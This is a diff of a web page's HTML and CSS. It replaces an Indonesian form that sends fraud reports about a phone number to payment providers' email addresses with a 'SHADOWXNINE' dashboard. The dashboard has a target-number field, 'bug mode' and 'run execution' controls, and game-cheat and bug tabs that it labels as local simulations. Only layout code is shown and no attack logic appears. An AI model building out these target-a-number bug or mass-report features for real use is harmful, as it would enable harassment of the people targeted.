-    width: 6px; height: 6px; background: #fff; flex: none;
-    animation: blink 1.6s steps(2,end) infinite;
-  }
+/* =============== SHEET =============== */
+.sheet-wrap{position:fixed;inset:0;z-index:100;display:none;align-items:flex-end;justify-content:center}
+.sheet-wrap.open{display:flex}
+.sheet-bg{
+  position:absolute;inset:0;background:rgba(0,0,0,.72);
+  backdrop-filter:blur(3px);animation:fadeIn .2s ease;
+}
+.sheet{
+  position:relative;width:100%;max-width:560px;max-height:82dvh;overflow-y:auto;
+  padding:14px 18px calc(22px + var(--safe-b));
+  background:linear-gradient(175deg,#131319,#0a0a0f);
+  border:1px solid var(--line2);border-bottom:none;
+  animation:sheetUp .3s ease;
+}
+.sheet-handle{width:44px;height:3px;background:#333;margin:4px auto 14px}
+.sheet h3{
+  display:flex;align-items:center;gap:9px;
+  font-size:16px;letter-spacing:2px;margin-bottom:12px;
+}
+.sheet h3 .s-ico{
+  width:32px;height:32px;flex:0 0 auto;display:grid;place-items:center;
+  background:#d9233d14;border:1px solid var(--red);color:var(--red2);font-size:14px;
+}
 
-  .banner .fallback-text {
-    font-size: 10px; letter-spacing: .3em; color: var(--txt-mute); position: relative; z-index: 3;
-  }
+.list{display:flex;flex-direction:column;gap:7px;margin-top:12px}
+.list-item{
+  display:flex;align-items:center;gap:10px;padding:11px;
+  border:1px solid var(--line2);background:#0c0c11;
+}
+.list-item .mini{
+  width:30px;height:30px;flex:0 0 auto;display:grid;place-items:center;
+  background:var(--red);color:#fff;font-family:'Share Tech Mono',monospace;
+  font-size:10px;position:relative;
+}
+.list-item .mini:after{
+  content:"";position:absolute;right:-2px;bottom:-2px;
+  width:7px;height:7px;border-radius:50%;
+  background:var(--green);border:1px solid var(--panel2);
+}
+.list-item .lt{flex:1;min-width:0}
+.list-item .lt strong{display:block;font-size:12px;letter-spacing:1px}
+.list-item .lt span{
+  display:block;color:var(--muted);font-family:'Share Tech Mono',monospace;
+  font-size:9.5px;margin-top:2px;
+}
+.tag{
+  font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:1px;
+  padding:3px 8px;border:1px solid var(--red);color:var(--red2);
+  background:#d9233d14;white-space:nowrap;
+}
+.tag.gold{border-color:var(--gold);color:var(--gold);background:#f5c51814}
 
-  /* ============ SECTIONS ============ */
-  .section { margin-top: 36px; opacity: 0; transform: translateY(20px); }
-  .section.in {
-    opacity: 1; transform: none;
-    transition: opacity 700ms var(--ease), transform 700ms var(--ease);
-  }
+.field{
+  width:100%;height:42px;margin-top:6px;padding:0 12px;
+  border:1px solid var(--line2);background:#09090e;color:white;
+  font-family:Rajdhani,sans-serif;font-size:14px;outline:none;
+}
+.field:focus{border-color:var(--red);box-shadow:0 0 10px #d9233d22}
+.seg{display:flex;gap:6px;margin-top:7px}
+.seg button{
+  flex:1;padding:9px 6px;border:1px solid var(--line2);
+  background:#0c0c11;color:#c6c6cf;
+  font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:1px;
+  transition:.2s;
+}
+.seg button.on{background:var(--red);border-color:var(--red);color:#fff}
 
-  .panel {
-    border: 1px solid var(--line);
-    background: var(--panel);
-    padding: 20px; position: relative; overflow: hidden;
-  }
-  .panel::after {
-    content: ''; position: absolute; inset: 0;
-    border: 1px solid rgba(255,255,255,.35);
-    opacity: 0; pointer-events: none;
-    transition: opacity var(--med) var(--ease);
-  }
-  .panel:hover::after { opacity: 1; }
+/* =============== TOAST =============== */
+#toast{
+  position:fixed;left:50%;bottom:calc(90px + var(--safe-b));z-index:120;
+  transform:translate(-50%,90px);
+  max-width:min(340px,calc(100vw - 40px));
+  padding:11px 20px;background:var(--panel);
+  border:1px solid var(--red);color:var(--white);
+  font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;
+  text-align:center;box-shadow:0 10px 30px #000a,0 0 24px #d9233d44;
+  opacity:0;pointer-events:none;
+  transition:transform .35s cubic-bezier(.22,1.2,.3,1),opacity .3s ease;
+}
+#toast.show{opacity:1;transform:translate(-50%,0)}
+#toast.ok{border-color:var(--green);box-shadow:0 10px 30px #000a,0 0 24px #00d99a44}
+#toast.warn{border-color:var(--amber);box-shadow:0 10px 30px #000a,0 0 24px #e7b34c44}
+#toast.gold{border-color:var(--gold);box-shadow:0 10px 30px #000a,0 0 24px #f5c51844}
 
-  .field-head {
-    display: flex; align-items: center; justify-content: space-between;
-    gap: 12px; margin-bottom: 10px;
-  }
-  .field-head label {
-    font-size: 10.5px; letter-spacing: .3em; text-transform: uppercase;
-    color: var(--txt-dim); transition: color var(--fast) var(--ease);
-  }
-  .field.active .field-head label { color: #fff; }
-  .field-head .counter {
-    font-size: 10.5px; letter-spacing: .12em; color: var(--txt-mute);
-    font-variant-numeric: tabular-nums;
-  }
+/* =============== SPLASH =============== */
+#splash{
+  position:fixed;inset:0;z-index:200;display:grid;place-items:center;
+  background:var(--bg);transition:opacity .45s ease,visibility .45s;
+}
+#splash.hide{opacity:0;visibility:hidden}
+.splash-in{display:flex;flex-direction:column;align-items:center;gap:14px}
+.splash-logo{
+  width:66px;height:66px;display:grid;place-items:center;
+  background:var(--red);color:#fff;
+  font-family:'Share Tech Mono',monospace;font-size:22px;font-weight:700;
+  letter-spacing:1px;box-shadow:0 0 40px #d9233d88;animation:pulse 1.4s infinite;
+}
+.splash-in span{
+  font-family:'Share Tech Mono',monospace;font-size:10px;letter-spacing:4px;
+  color:var(--red2);
+}
 
-  .control {
-    width: 100%; background: var(--panel-2); color: #fff;
-    border: 1px solid var(--line); border-radius: 0;
-    padding: 12px 14px; font: inherit; font-size: 13.5px;
-    letter-spacing: .02em; outline: none;
-    transition: box-shadow var(--fast) var(--ease), background var(--fast) var(--ease), border-color var(--fast) var(--ease);
-    -webkit-appearance: none; appearance: none;
-  }
-  .control::placeholder { color: var(--txt-mute); transition: opacity var(--fast) var(--ease); }
-  .control:focus { background: #0d0d0d; }
-  .control:focus::placeholder { opacity: .35; }
-  .control:focus-visible { outline: 1px solid #fff; outline-offset: 2px; }
+footer{
+  text-align:center;padding:25px 10px 10px;color:#55555e;
+  font:10px 'Share Tech Mono',monospace;letter-spacing:2px;line-height:2;
+}
+footer b{color:var(--red2)}
 
-  .field { position: relative; }
-  .field .trace {
-    position: absolute; inset: 0; pointer-events: none;
-    opacity: 0; transition: opacity var(--med) var(--ease);
-  }
-  .field.active .trace,
-  .field:focus-within .trace { opacity: 1; }
-  .field .trace::before,
-  .field .trace::after { content: ''; position: absolute; background: #fff; }
-  .field .trace::before {
-    top: -1px; left: -1px; height: 1px; width: 100%;
-    transform: scaleX(0); transform-origin: left;
-    animation: traceH 2.4s linear infinite;
-  }
-  .field .trace::after {
-    top: -1px; right: -1px; width: 1px; height: 100%;
-    transform: scaleY(0); transform-origin: top;
-    animation: traceV 2.4s linear infinite;
-  }
-  @keyframes traceH {
-    0% { transform: scaleX(0); transform-origin: left; }
-    45% { transform: scaleX(1); transform-origin: left; }
-    55% { transform: scaleX(1); transform-origin: right; }
-    100% { transform: scaleX(0); transform-origin: right; }
-  }
-  @keyframes traceV {
-    0% { transform: scaleY(0); transform-origin: top; opacity: 0; }
-    10% { opacity: 1; }
-    45% { transform: scaleY(1); transform-origin: top; }
-    55% { transform: scaleY(1); transform-origin: bottom; }
-    100% { transform: scaleY(0); transform-origin: bottom; opacity: 0; }
-  }
+/* =============== ADMIN =============== */
+.admin-header{
+  display:flex;align-items:center;gap:10px;margin-bottom:16px;
+  padding:14px;border:1px solid #5a4a10;background:linear-gradient(145deg,#1a1508,#100c05);
+}
+.admin-header .admin-badge{
+  width:44px;height:44px;flex:0 0 auto;display:grid;place-items:center;
+  background:var(--gold);color:#09090d;
+  font-family:'Share Tech Mono',monospace;font-weight:700;font-size:16px;
+  box-shadow:0 0 20px #f5c51844;
+}
+.admin-header .admin-info{flex:1;min-width:0}
+.admin-header .admin-info strong{
+  display:block;font-size:15px;letter-spacing:2px;color:var(--gold);
+  line-height:1.2;
+}
+.admin-header .admin-info span{
+  display:block;color:var(--muted);font-family:'Share Tech Mono',monospace;
+  font-size:10px;letter-spacing:1.5px;margin-top:3px;
+}
 
-  select.control {
-    padding-right: 38px;
-    background-image:
-      linear-gradient(45deg, transparent 50%, #fff 50%),
-      linear-gradient(135deg, #fff 50%, transparent 50%);
-    background-position:
-      calc(100% - 18px) calc(50% - 2px),
-      calc(100% - 12px) calc(50% - 2px);
-    background-size: 6px 6px, 6px 6px;
-    background-repeat: no-repeat;
-    cursor: pointer;
-    transition: background-color var(--fast) var(--ease);
-  }
-  select.control:hover { background-color: #0f0f0f; }
-  select.control option { background: #000; color: #fff; }
+.admin-form{
+  display:grid;grid-template-columns:1fr 1fr;gap:10px;
+  margin-top:8px;
+}
+.admin-form.single{grid-template-columns:1fr}
+.admin-form input,.admin-form select{
+  width:100%;height:42px;padding:0 12px;
+  border:1px solid var(--line2);background:#09090e;color:white;
+  font-family:Rajdhani,sans-serif;font-size:14px;outline:none;
+}
+.admin-form input:focus,.admin-form select:focus{
+  border-color:var(--gold);box-shadow:0 0 10px #f5c51822;
+}
 
-  textarea.control { min-height: 260px; resize: vertical; line-height: 1.65; }
+.user-table{
+  width:100%;border-collapse:collapse;
+  margin-top:12px;
+  font-family:'Share Tech Mono',monospace;font-size:11px;
+}
+.user-table th{
+  text-align:left;padding:9px 8px;
+  border-bottom:1px solid var(--line);
+  color:var(--muted2);letter-spacing:1.2px;font-weight:400;
+  font-size:10px;
+}
+.user-table td{
+  padding:10px 8px;border-bottom:1px solid var(--line);
+  color:#d8d8e0;letter-spacing:.5px;
+  vertical-align:middle;
+}
+.user-table td:first-child{color:#fff;font-weight:700;letter-spacing:1px}
+.user-table .row-actions{display:flex;gap:6px;flex-wrap:wrap}
+.user-table .row-actions button{
+  font-family:'Share Tech Mono',monospace;font-size:9px;letter-spacing:1px;
+  padding:4px 9px;border:1px solid #7a1524;color:var(--red2);
+  background:#d9233d14;transition:.2s;
+}
+.user-table .row-actions button:hover{background:#d9233d33}
+.user-table .row-actions button.promote{
+  border-color:#5a4a10;color:var(--gold);background:#f5c51814;
+}
+.user-table .row-actions button.promote:hover{background:#f5c51833}
 
-  .field.invalid .control {
-    box-shadow: inset 0 0 0 1px #fff, 0 0 0 1px #fff;
-    animation: shake 320ms var(--ease);
-  }
-  @keyframes shake {
-    0%,100% { transform: translateX(0); }
-    25% { transform: translateX(-4px); }
-    75% { transform: translateX(4px); }
-  }
+.empty-state{
+  text-align:center;padding:24px 10px;color:var(--muted);
+  font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;
+  border:1px dashed var(--line);
+}
 
-  .err-line {
-    margin-top: 8px; font-size: 11px;
-    letter-spacing: .1em; text-transform: uppercase; color: #fff;
-    border-left: 1px solid #fff; padding-left: 8px;
-    max-height: 0; opacity: 0; overflow: hidden;
-    transition: max-height var(--med) var(--ease), opacity var(--med) var(--ease), margin var(--med) var(--ease);
-  }
-  .field.invalid .err-line { max-height: 40px; opacity: 1; }
+/* =============== ANIMATIONS =============== */
+@keyframes enter{from{opacity:0;transform:translateY(12px)}to{opacity:1;transform:translateY(0)}}
+@keyframes pulse{50%{opacity:.5;transform:scale(1.08)}}
+@keyframes fadeIn{from{opacity:0}to{opacity:1}}
+@keyframes sheetUp{from{transform:translateY(100%)}to{transform:none}}
+@keyframes typeBounce{0%,60%,100%{opacity:.3}30%{opacity:1;transform:translateY(-3px)}}
 
-  /* ============ TARGETS ============ */
-  .targets { display: grid; gap: 10px; }
-  .target {
-    position: relative;
-    display: flex; align-items: center; justify-content: space-between;
-    gap: 14px;
-    border: 1px solid var(--line);
-    background: var(--panel-2);
-    padding: 14px 16px;
-    cursor: pointer; user-select: none;
-    transition: transform var(--fast) var(--ease), background var(--fast) var(--ease), box-shadow var(--med) var(--ease);
-    overflow: hidden;
-  }
-  .target::before {
-    content: ''; position: absolute; left: 0; top: 0; bottom: 0;
-    width: 2px; background: #fff;
-    transform: scaleY(0); transform-origin: top;
-    transition: transform var(--med) var(--ease);
-  }
-  .target:hover { transform: translateY(-2px); background: #101010; }
-  .target:hover::before { transform: scaleY(1); }
-  .target.selected { background: #0f0f0f; box-shadow: inset 0 0 0 1px #fff; }
-  .target.selected::before { transform: scaleY(1); }
-
-  .target .meta .name { font-size: 13px; letter-spacing: .18em; text-transform: uppercase; }
-  .target .meta .mail {
-    font-size: 11px; color: var(--txt-dim); margin-top: 4px;
-    word-break: break-all; letter-spacing: .04em;
-  }
-  .target .meta .mail span { display: block; }
-  .target .mark {
-    width: 18px; height: 18px; border: 1px solid #fff;
-    position: relative; flex: none; transition: background var(--fast) var(--ease);
-  }
-  .target .mark::after {
-    content: ''; position: absolute; inset: 3px; background: #fff;
-    transform: scale(0); transition: transform 220ms var(--ease);
-  }
-  .target.selected .mark::after { transform: scale(1); }
-
-  /* ============ BUTTONS ============ */
-  .btn {
-    position: relative; width: 100%;
-    display: inline-flex; align-items: center; justify-content: center; gap: 10px;
-    padding: 14px 18px;
-    border: 1px solid var(--line); border-radius: 0;
-    background: #000; color: #fff;
-    font: inherit; font-size: 12px;
-    letter-spacing: .28em; text-transform: uppercase;
-    cursor: pointer; overflow: hidden;
-    transition: background var(--fast) var(--ease), color var(--fast) var(--ease), transform var(--fast) var(--ease);
-    -webkit-tap-highlight-color: transparent;
-  }
-  .btn .ico { display: inline-block; transition: transform var(--med) var(--ease); }
-  .btn:hover:not(:disabled) { background: #fff; color: #000; }
-  .btn:hover:not(:disabled) .ico { transform: translateX(4px); }
-  .btn:active:not(:disabled) { transform: scale(.985); }
-  .btn:focus-visible { outline: 1px solid #fff; outline-offset: 3px; }
-  .btn:disabled { opacity: .4; cursor: not-allowed; }
-  .btn .ripple {
-    position: absolute; border-radius: 50%;
-    background: rgba(255,255,255,.35);
-    transform: scale(0); pointer-events: none;
-    animation: ripple 620ms var(--ease) forwards;
-  }
-  .btn:hover:not(:disabled) .ripple { background: rgba(0,0,0,.15); }
-  @keyframes ripple { to { transform: scale(3.2); opacity: 0; } }
-
-  .btn.solid { background: #fff; color: #000; }
-  .btn.solid:hover:not(:disabled) { background: #000; color: #fff; }
-  .btn.solid .ripple { background: rgba(0,0,0,.2); }
-  .btn.solid:hover:not(:disabled) .ripple { background: rgba(255,255,255,.35); }
-
-  .btn.loading .label { opacity: 0; }
-  .btn .spinner {
-    position: absolute; width: 16px; height: 16px;
-    border: 1px solid rgba(255,255,255,.25);
-    border-top-color: #fff; opacity: 0;
-    animation: spin 700ms linear infinite; pointer-events: none;
-  }
-  .btn:hover:not(:disabled) .spinner { border-color: rgba(0,0,0,.25); border-top-color: #000; }
-  .btn.loading .spinner { opacity: 1; }
-
-  .btn-row { display: grid; gap: 10px; margin-top: 22px; }
-
-  /* ============ TOAST ============ */
-  .toast-stack {
-    position: fixed; right: 16px; bottom: 16px; z-index: 5000;
-    display: flex; flex-direction: column; gap: 8px;
-    max-width: min(360px, calc(100vw - 32px));
-  }
-  .toast {
-    border: 1px solid #fff; background: #000; color: #fff;
-    padding: 12px 14px; font-size: 11.5px; letter-spacing: .06em;
-    display: flex; align-items: flex-start; gap: 10px;
-    transform: translateX(120%); opacity: 0;
-    animation: toastIn 380ms var(--ease) forwards;
-  }
-  .toast.out { animation: toastOut 300ms var(--ease) forwards; }
-  @keyframes toastIn { to { transform: translateX(0); opacity: 1; } }
-  @keyframes toastOut { to { transform: translateX(120%); opacity: 0; } }
-  .toast .mark { width: 12px; height: 12px; border: 1px solid #fff; flex: none; margin-top: 2px; position: relative; }
-  .toast.success .mark::after { content: ''; position: absolute; inset: 2px; background: #fff; animation: markPop 300ms var(--ease); }
-  .toast.error .mark::after { content: ''; position: absolute; inset: 2px; border: 1px solid #fff; background: transparent; transform: rotate(45deg) scale(.7); animation: markPop 300ms var(--ease); }
-  .toast.info .mark::after { content: ''; position: absolute; left: 50%; top: 2px; bottom: 2px; width: 1px; background: #fff; transform: translateX(-50%); }
-  @keyframes markPop { from { opacity: 0; transform: scale(0); } to { opacity: 1; } }
-
-  /* ============ MODAL ============ */
-  .modal-scrim {
-    position: fixed; inset: 0; background: rgba(0,0,0,.85);
-    z-index: 4000; display: none; align-items: center; justify-content: center;
-    padding: 20px; opacity: 0; transition: opacity var(--med) var(--ease);
-  }
-  .modal-scrim.open { display: flex; opacity: 1; }
-  .modal {
-    width: 100%; max-width: 460px;
-    border: 1px solid #fff; background: #000; padding: 24px;
-    transform: scale(.94); opacity: 0;
-    animation: modalIn 380ms var(--ease) forwards;
-  }
-  @keyframes modalIn { to { transform: scale(1); opacity: 1; } }
-  .modal h3 { font-size: 14px; letter-spacing: .3em; text-transform: uppercase; margin-bottom: 14px; }
-  .modal .body { font-size: 12px; color: var(--txt-dim); line-height: 1.7; }
-  .modal .body b { color: #fff; font-weight: 500; }
-  .modal .body ul { list-style: none; margin: 10px 0 0; padding: 0; }
-  .modal .body li { padding: 6px 0; border-bottom: 1px dashed rgba(255,255,255,.15); font-size: 11.5px; word-break: break-all; }
-  .modal .body li:last-child { border-bottom: none; }
-  .modal .row { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 22px; }
-
-  /* ============ BACK TO TOP ============ */
-  .totop {
-    position: fixed; right: 16px; bottom: 16px;
-    width: 42px; height: 42px;
-    border: 1px solid #fff; background: #000; color: #fff;
-    display: grid; place-items: center; cursor: pointer;
-    opacity: 0; transform: translateY(12px);
-    transition: opacity var(--med) var(--ease), transform var(--med) var(--ease), background var(--fast) var(--ease), color var(--fast) var(--ease);
-    z-index: 3000;
-  }
-  .totop.show { opacity: 1; transform: none; }
-  .totop:hover { background: #fff; color: #000; }
-  .totop:active { transform: scale(.94); }
-  .totop::before {
-    content: ''; width: 8px; height: 8px;
-    border-top: 1px solid currentColor;
-    border-left: 1px solid currentColor;
-    transform: rotate(45deg) translate(1px,1px);
-  }
-
-  /* ============ FOOTER ============ */
-  .foot {
-    margin-top: 40px; padding: 20px 0 0;
-    border-top: 1px solid var(--line);
-    display: flex; justify-content: space-between; align-items: center;
-    gap: 12px; font-size: 10.5px; letter-spacing: .18em;
-    text-transform: uppercase; color: var(--txt-mute); flex-wrap: wrap;
-  }
-  .foot .status { display: flex; align-items: center; gap: 8px; }
-  .foot .status .dot { width: 6px; height: 6px; background: #fff; animation: blink 1.6s steps(2,end) infinite; }
-
-  .hint {
-    margin-top: 14px; font-size: 11px; color: var(--txt-mute);
-    letter-spacing: .04em; line-height: 1.7;
-    border-left: 1px solid var(--line-dim); padding-left: 10px;
-  }
-
-  @media (max-width: 520px) {
-    .shell { padding: 20px 14px 90px; }
-    .topbar { padding: 12px 14px; }
-    .nav { gap: 12px; }
-    .nav a { font-size: 10px; }
-    .panel { padding: 16px; }
-    .hero { margin-top: 28px; }
-    textarea.control { min-height: 220px; }
-    .modal .row { grid-template-columns: 1fr; }
-    .banner .frame { aspect-ratio: 16 / 8; }
-    .banner .cap { font-size: 9px; letter-spacing: .22em; }
-  }
-
-  @media (prefers-reduced-motion: reduce) {
-    *, *::before, *::after {
-      animation-duration: 1ms !important;
-      animation-iteration-count: 1 !important;
-      transition-duration: 1ms !important;
-    }
-    .section { opacity: 1 !important; transform: none !important; }
-    .loader { display: none !important; }
-    .banner, .banner .frame::before { animation: none !important; }
-  }
+/* =============== RESPONSIVE =============== */
+@media(max-width:600px){
+  .dashboard{padding:14px;padding-bottom:calc(14px + var(--safe-b))}
+  .section{padding:17px}
+  .mode-grid{grid-template-columns:repeat(2,1fr)}
+  .stat{padding:12px 10px}
+  .stat h2{font-size:18px}
+  .header-brand{font-size:19px}
+  .tab{padding:10px 11px;font-size:10px}
+  .mode strong{font-size:13px}
+  .admin-form{grid-template-columns:1fr}
+  .user-table{font-size:10px}
+  .user-table th,.user-table td{padding:8px 5px}
+}
+@media(prefers-reduced-motion:reduce){
+  *{animation-duration:.01ms!important;animation-iteration-count:1!important;transition-duration:.01ms!important}
+  html{scroll-behavior:auto}
+}
+::-webkit-scrollbar{width:6px;height:6px}
+::-webkit-scrollbar-track{background:transparent}
+::-webkit-scrollbar-thumb{background:#2a2a32}
+::-webkit-scrollbar-thumb:hover{background:var(--red)}
+::selection{background:var(--red);color:#fff}
 </style>
 </head>
 <body>
 
-  <div class="loader" id="loader" aria-hidden="true">
-    <div class="loader-inner">
-      <div class="loader-head">
-        <span>REPORT//SYS</span>
-        <span class="pulse"></span>
-      </div>
+<!-- SPLASH -->
+<div id="splash">
+  <div class="splash-in">
+    <div class="splash-logo">S9</div>
+    <span>SHADOWXNINE</span>
+  </div>
+</div>
 
-      <div class="loader-title">Menyiapkan sistem<span class="cursor"></span></div>
+<!-- LOGIN -->
+<div class="login-screen" id="loginScreen">
+  <div class="login-box">
+    <div class="brand-logo">SHADOW <span>X</span> NINE</div>
+    <div class="brand-sub">PRIVATE INTERFACE / AUTHENTICATION</div>
+    <div class="login-divider"></div>
+    <div class="label">USERNAME</div>
+    <input id="username" placeholder="Enter username" autocomplete="off">
+    <div class="label">PASSWORD</div>
+    <input id="password" type="password" placeholder="Enter password" autocomplete="off">
+    <button class="primary" onclick="login()">ACCESS SYSTEM</button>
+    <div class="error" id="error"></div>
+    <div class="brand-sub" style="margin-top:25px">SHADOWXNINE CORE / BUILD 01</div>
+  </div>
+</div>
 
-      <div class="loader-log" id="loaderLog"></div>
+<!-- DASHBOARD -->
+<main class="dashboard hidden" id="dashboard">
 
-      <div class="loader-bar"><i id="loaderBar"></i></div>
-
-      <div class="loader-meta">
-        <span id="loaderPct">0%</span>
-        <span id="loaderStep">BOOT</span>
-      </div>
-
-      <div class="loader-ring" aria-hidden="true"></div>
+  <header>
+    <div class="header-brand">SHADOW <span>X</span> NINE</div>
+    <div style="display:flex;align-items:center;gap:10px;flex-wrap:wrap">
+      <div class="header-status" id="headerStatus"><i></i>SYSTEM ONLINE</div>
+      <button class="btn-logout" onclick="logout()">LOGOUT</button>
     </div>
-  </div>
+  </header>
 
-  <div class="bg-layer" aria-hidden="true">
-    <div class="bg-grid fade-in"></div>
-    <div class="bg-scan fade-in"></div>
-    <div class="bg-sweep"></div>
-    <div class="bg-orb a"></div>
-    <div class="bg-orb b"></div>
-    <div class="bg-orb c"></div>
-    <div id="dots"></div>
-  </div>
+  <nav class="tabs" id="tabs">
+    <button class="tab active" data-tab="home">HOME</button>
+    <button class="tab" data-tab="cheat">CHEAT</button>
+    <button class="tab" data-tab="bug">BUG</button>
+    <button class="tab" data-tab="ultis">ULTIS</button>
+    <button class="tab" data-tab="chat">CHAT</button>
+    <button class="tab admin-tab hidden" id="tabAdminBtn" data-tab="admin">ADMIN</button>
+    <button class="tab" data-tab="about">ABOUT</button>
+  </nav>
 
-  <main class="shell" id="shell">
-
-    <header class="topbar">
-      <div class="brand">
-        <span class="glyph"></span>
-        <span>REPORT//SYS</span>
-        <span class="dot-live"></span>
+  <!-- HOME -->
+  <section class="tab-page" id="tab-home">
+    <div class="stats">
+      <div class="stat">
+        <small>SYSTEM STATUS</small>
+        <h2 style="color:var(--green)">ONLINE</h2>
       </div>
-      <nav class="nav">
-        <a href="#form">FORM</a>
-        <a href="#send">KIRIM</a>
-      </nav>
-    </header>
+      <div class="stat">
+        <small>TOTAL RUNS</small>
+        <h2 id="total">00</h2>
+      </div>
+      <div class="stat">
+        <small>ENGINE</small>
+        <h2 id="engineStatus">READY</h2>
+      </div>
+    </div>
 
-    <section class="hero">
-      <div class="kicker">LAPORAN PENIPUAN</div>
-      <h1>Kirim laporan resmi<span class="cursor"></span></h1>
-      <p>Pilih format, isi nomor terlapor, lalu kirim ke semua alamat email resmi tiap payment. Semua proses berjalan di perangkat Anda.</p>
+    <section class="section">
+      <div class="section-heading"><span>01 /</span> CONFIGURATION</div>
+      <div class="label">TARGET NUMBER</div>
+      <input id="target" type="tel" placeholder="62xxxxxxxxxx" inputmode="numeric">
+      <div class="label">SELECT BUG MODE</div>
+      <div class="mode-grid" id="bugModeGrid"></div>
+      <button class="run" id="runButton" onclick="startSimulation()">RUN EXECUTION</button>
     </section>
 
-    <section class="banner" id="banner" aria-label="Banner">
-      <div class="frame" id="bannerFrame">
-        <img
-          id="bannerImg"
-          src="https://files.catbox.moe/l2ds3k.jpg"
-          alt="Banner laporan penipuan"
-          referrerpolicy="no-referrer"
-          style="position:absolute; inset:0; z-index:1;">
-        <span class="fallback-text" style="display:none; z-index:0;">BANNER UNAVAILABLE</span>
+    <section class="section">
+      <div class="section-heading"><span>02 /</span> SYSTEM CONSOLE</div>
+      <div class="terminal">
+        <div class="terminal-header">
+          <span>SHADOWXNINE CORE</span>
+          <span>LOCAL SESSION</span>
+        </div>
+        <div id="logs">
+          <div class="log good">[CORE] System initialized.</div>
+          <div class="log">[CORE] Awaiting command...</div>
+        </div>
       </div>
-      <div class="cap">
-        <span><b>//</b> OFFICIAL BANNER</span>
-        <span style="display:flex;align-items:center;gap:8px;">
-          <span class="dot"></span>
-          <span>SECURE CHANNEL</span>
-        </span>
+      <div class="progress-track"><div class="progress" id="progress"></div></div>
+      <div id="result" class="hidden"></div>
+    </section>
+
+    <section class="section">
+      <div class="section-heading"><span>03 /</span> SESSION HISTORY</div>
+      <div id="history">
+        <div style="color:#666;font-size:13px;font-family:'Share Tech Mono',monospace">NO SESSION HISTORY AVAILABLE.</div>
       </div>
     </section>
 
-    <form id="reportForm" novalidate autocomplete="off">
-
-      <section class="section" id="form">
-        <div class="panel">
-
-          <div class="field" id="fieldTemplate">
-            <div class="field-head">
-              <label for="template">Format Laporan</label>
-              <span class="counter" id="fmtCount">25 FORMAT</span>
-            </div>
-            <div class="trace"></div>
-            <select id="template" class="control">
-              <option value="t1">Akun Game</option>
-              <option value="t2">Kerja Kamboja</option>
-              <option value="t3">Investasi Bodong</option>
-              <option value="t4">Pinjol Ilegal</option>
-              <option value="t5">Belanja Online</option>
-              <option value="t6">Tiket Konser Palsu</option>
-              <option value="t7">Undian Berhadiah</option>
-              <option value="t8">Penipuan Lowongan Kerja</option>
-              <option value="t9">Sewa Kamar Fiktif</option>
-              <option value="t10">Titip Investasi Kripto</option>
-              <option value="t11">Modus Kurir Paket</option>
-              <option value="t12">Donasi Bencana Palsu</option>
-              <option value="t13">Jual Beli Hewan Peliharaan</option>
-              <option value="t14">Transfer Salah Rekening</option>
-              <option value="t15">Top Up Game Palsu</option>
-              <option value="t16">Penipuan Arisan Online</option>
-              <option value="t17">Sewa Mobil Fiktif</option>
-              <option value="t18">Penipuan Les Privat</option>
-              <option value="t19">Skema Ponzi</option>
-              <option value="t20">Penipuan Endorse Produk</option>
-              <option value="t21">Pembekuan Akun Dana</option>
-              <option value="t22">Penipuan Jasa Review Palsu</option>
-              <option value="t23">Penipuan Tiket Travel</option>
-              <option value="t24">Penipuan Donasi Fiktif</option>
-              <option value="t25">Penipuan Pinjaman Online</option>
-            </select>
-          </div>
-
-          <div class="field" id="fieldPhone" style="margin-top:22px;">
-            <div class="field-head">
-              <label for="phone">Nomor Terlapor</label>
-              <span class="counter" id="phoneCount">0 / 13</span>
-            </div>
-            <div class="trace"></div>
-            <input id="phone" class="control" inputmode="numeric" placeholder="08xxxxxxxxxx" maxlength="13">
-            <div class="err-line">Nomor tidak valid. Contoh: 08123456789.</div>
-          </div>
-
-          <div class="field" id="fieldMessage" style="margin-top:22px;">
-            <div class="field-head">
-              <label for="message">Isi Laporan</label>
-              <span class="counter" id="msgCount">0 KARAKTER</span>
-            </div>
-            <div class="trace"></div>
-            <textarea id="message" class="control" spellcheck="false"></textarea>
-            <div class="err-line">Isi laporan terlalu pendek.</div>
-          </div>
-
+    <section class="section">
+      <div class="section-heading"><span>04 /</span> BACKGROUND SERVICE</div>
+      <div class="service-row">
+        <strong>SERVICE STATUS</strong>
+        <span class="svc-state" id="svcState">STOPPED</span>
+      </div>
+      <p style="color:var(--muted);font-size:12px;line-height:1.6;font-family:'Share Tech Mono',monospace">
+        Kontrol service latar belakang (simulasi lokal). Di build Android tombol ini dipetakan ke Foreground Service.
+      </p>
+      <div id="notifMock" class="hidden" style="margin-top:10px;padding:10px;border:1px solid var(--line2);background:#0c0c11;display:flex;align-items:center;gap:9px">
+        <span style="color:var(--green);font-size:16px">●</span>
+        <div style="flex:1">
+          <div style="font-size:11px;letter-spacing:1.5px">SHADOWXNINE CORE</div>
+          <div id="notifText" style="color:var(--muted);font-family:'Share Tech Mono',monospace;font-size:10px;margin-top:2px">Service berjalan · 00:00</div>
         </div>
-      </section>
+      </div>
+      <button class="btn2" id="btnService"><span id="btnServiceText">START SERVICE</span></button>
+    </section>
+  </section>
 
-      <section class="section" id="send">
-        <div class="panel">
-          <div class="field-head" style="margin-bottom:12px;">
-            <label>Tujuan Pengiriman</label>
-            <span class="counter">PILIH SATU</span>
+  <!-- CHEAT -->
+  <section class="tab-page hidden" id="tab-cheat">
+    <section class="section">
+      <div class="section-heading">
+        <span>CHEAT FF</span>
+        <span class="count" id="cheatCount">7 MODULES</span>
+      </div>
+      <p style="color:var(--muted);font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;margin-bottom:14px">
+        DEMO MODE — semua modul hanya mengubah tampilan lokal. Tidak ada injeksi game.
+      </p>
+      <div class="mode-grid" id="cheatGrid"></div>
+    </section>
+  </section>
+
+  <!-- BUG -->
+  <section class="tab-page hidden" id="tab-bug">
+    <section class="section">
+      <div class="section-heading">
+        <span>BUG DEMO</span>
+        <span class="count" id="bugCount">9 MENUS</span>
+      </div>
+      <p style="color:var(--muted);font-family:'Share Tech Mono',monospace;font-size:11px;letter-spacing:1px;margin-bottom:14px">
+        SEMUA MENU ADALAH SIMULASI UI — tidak ada fungsi menyerang / mengganggu target.
+      </p>
+      <div class="mode-grid" id="bugGrid"></div>
+    </section>
+  </section>
+
+  <!-- ULTIS -->
